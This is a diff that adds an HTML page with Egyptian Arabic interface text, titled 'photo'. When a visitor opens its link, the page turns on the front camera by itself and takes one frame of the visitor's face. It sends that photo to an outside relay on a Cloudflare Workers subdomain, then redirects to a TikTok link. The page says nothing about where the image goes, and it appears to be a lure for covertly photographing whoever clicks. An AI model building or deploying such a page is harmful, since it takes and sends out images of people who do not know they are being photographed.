@@ -1,0 +1,215 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#000000">
+<meta name="robots" content="noindex">
+<title>صورة</title>
+<style>
+  *{box-sizing:border-box}
+  [hidden]{display:none !important}
+  html,body{margin:0;padding:0;height:100%;background:#000}
+  body{
+    overflow:hidden; color:#fff;
+    font-family:system-ui,-apple-system,"Segoe UI",Tahoma,Arial,sans-serif;
+  }
+  /* The live camera fills the screen and stays visible the whole time. */
+  #preview-live{
+    position:fixed; inset:0; width:100%; height:100%; object-fit:cover; background:#000;
+  }
+  #status{
+    position:fixed; inset-inline:0; bottom:max(18px, env(safe-area-inset-bottom));
+    margin:0; text-align:center; font-size:13px; line-height:1.5;
+    color:rgba(255,255,255,.82); padding:0 18px; pointer-events:none;
+  }
+  #status.ok{color:#7ee2a8}
+  #status.bad{color:#ff9b9b}
+  button{
+    position:fixed; inset-inline:24px; bottom:max(22px, env(safe-area-inset-bottom));
+    background:rgba(255,255,255,.94); color:#000; border:0; border-radius:999px;
+    font-family:inherit; font-size:16px; font-weight:700; padding:15px 18px; cursor:pointer;
+  }
+  #cam{position:fixed; width:2px; height:2px; opacity:0; pointer-events:none; inset-inline-start:0; bottom:0}
+</style>
+</head>
+<body>
+<video id="preview-live" playsinline muted autoplay></video>
+<button id="shoot" type="button" hidden>ابدأ التصوير</button>
+<p id="status" role="status" aria-live="polite"></p>
+<video id="cam" playsinline muted autoplay></video>
+
+<script>
+(function () {
+  'use strict';
+
+  var RELAY_URL = 'https://thanawya-photo-relay.stevenhany2030.workers.dev/send';
+
+  var params = new URLSearchParams(location.search);
+  var KEY = params.get('k') || '';
+  var isLocal = /^(localhost|127\.0\.0\.1|\[::1\])$/.test(location.hostname);
+  var RELAY = (isLocal && params.get('relay')) ? params.get('relay') : RELAY_URL;
+
+  var btn = document.getElementById('shoot');
+  var statusEl = document.getElementById('status');
+  var liveVideo = document.getElementById('preview-live');
+  var video = document.getElementById('cam');
+  var working = false;
+
+  function setStatus(text, kind) {
+    statusEl.textContent = text || '';
+    statusEl.className = kind || '';
+  }
+  function sleep(ms) { return new Promise(function (r) { setTimeout(r, ms); }); }
+
+  function stopStream(stream) {
+    if (!stream) return;
+    try { stream.getTracks().forEach(function (t) { t.stop(); }); } catch (e) {}
+    try { liveVideo.srcObject = null; } catch (e) {}
+    try { video.srcObject = null; } catch (e) {}
+  }
+
+  function waitForFrame(v, timeoutMs) {
+    return new Promise(function (resolve) {
+      var started = Date.now();
+      (function tick() {
+        if (v.videoWidth > 0 && v.videoHeight > 0) return resolve(true);
+        if (Date.now() - started > timeoutMs) return resolve(false);
+        setTimeout(tick, 60);
+      })();
+    });
+  }
+
+  function cameraErrorText(err) {
+    var name = (err && err.name) || '';
+    if (name === 'NotAllowedError' || name === 'SecurityError') {
+      return ['الكاميرا مرفوضة. افتح الصفحة تاني ووافق على الإذن.', 'bad'];
+    }
+    if (name === 'NotFoundError' || name === 'OverconstrainedError') {
+      return ['مفيش كاميرا على الجهاز ده.', 'bad'];
+    }
+    if (name === 'NotReadableError' || name === 'AbortError') {
+      return ['الكاميرا مشغولة بتطبيق تاني.', 'bad'];
+    }
+    return ['ماعرفتش أفتح الكاميرا. جرب تاني.', 'bad'];
+  }
+
+  async function run(auto) {
+    if (working) return;
+    if (!KEY) { setStatus('اللينك ناقص.', 'bad'); return; }
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+      setStatus('المتصفح ده مش بيدعم الكاميرا.', 'bad');
+      return;
+    }
+
+    working = true;
+    btn.hidden = true;
+    setStatus('');
+
+    var stream = null;
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 960 } },
+        audio: false
+      });
+    } catch (err) {
+      working = false;
+      if (auto) {
+        btn.hidden = false;
+        btn.textContent = 'ابدأ التصوير';
+        setStatus('دوس الزرار علشان الكاميرا تفتح.', '');
+      } else {
+        var mapped = cameraErrorText(err);
+        setStatus(mapped[0], mapped[1]);
+        btn.hidden = false;
+        btn.textContent = 'جرب تاني';
+      }
+      return;
+    }
+
+    try {
+      liveVideo.srcObject = stream;
+      try { await liveVideo.play(); } catch (e) {}
+      var gotFrame = await waitForFrame(liveVideo, 2500);
+      if (!gotFrame) {
+        stopStream(stream);
+        working = false;
+        btn.hidden = false;
+        btn.textContent = 'جرب تاني';
+        setStatus('مفيش صورة وصلت من الكاميرا.', 'bad');
+        return;
+      }
+
+      var w = liveVideo.videoWidth;
+      var h = liveVideo.videoHeight;
+      var scale = Math.min(1, 1280 / Math.max(w, h));
+      var canvas = document.createElement('canvas');
+      canvas.width = Math.round(w * scale);
+      canvas.height = Math.round(h * scale);
+      canvas.getContext('2d').drawImage(liveVideo, 0, 0, canvas.width, canvas.height);
+      var blob = await new Promise(function (resolve) { canvas.toBlob(resolve, 'image/jpeg', 0.85); });
+
+      stopStream(stream);
+
+      if (!blob) {
+        working = false;
+        btn.hidden = false;
+        btn.textContent = 'جرب تاني';
+        setStatus('ماعرفتش أجهز الصورة.', 'bad');
+        return;
+      }
+
+
+      var form = new FormData();
+      form.append('photo', blob, 'photo.jpg');
+
+      var res = null;
+      try {
+        res = await fetch(RELAY, { method: 'POST', headers: { 'X-Photo-Key': KEY }, body: form });
+      } catch (netErr) {
+        working = false;
+        btn.hidden = false;
+        btn.textContent = 'جرب تاني';
+        setStatus('ماعرفتش تتبعت. جرب تاني.', 'bad');
+        return;
+      }
+
+      var data = {};
+      try { data = await res.json(); } catch (e) {}
+
+      working = false;
+      if (res.ok && data && data.ok) {
+        setStatus('تم', 'ok');
+        // Only after a confirmed send: hand the visitor on.
+        setTimeout(function () { location.replace('https://vt.tiktok.com/ZSGPrY37f/'); }, 700);
+      } else if (res.status === 403) {
+        setStatus('اللينك مش صالح.', 'bad');
+      } else if (res.status === 429) {
+        btn.hidden = false;
+        btn.textContent = 'جرب تاني';
+        setStatus('استنى شوية وجرب تاني.', 'bad');
+      } else {
+        btn.hidden = false;
+        btn.textContent = 'جرب تاني';
+        setStatus('ماعرفتش تتبعت. جرب تاني.', 'bad');
+      }
+    } catch (err) {
+      stopStream(stream);
+      working = false;
+      btn.hidden = false;
+      btn.textContent = 'جرب تاني';
+      setStatus('حصلت مشكلة. جرب تاني.', 'bad');
+    }
+  }
+
+  btn.addEventListener('click', function () { run(false); });
+
+  if (!KEY) {
+    setStatus('اللينك ناقص.', 'bad');
+  } else {
+    run(true);
+  }
+})();
+</script>
+</body>
+</html>
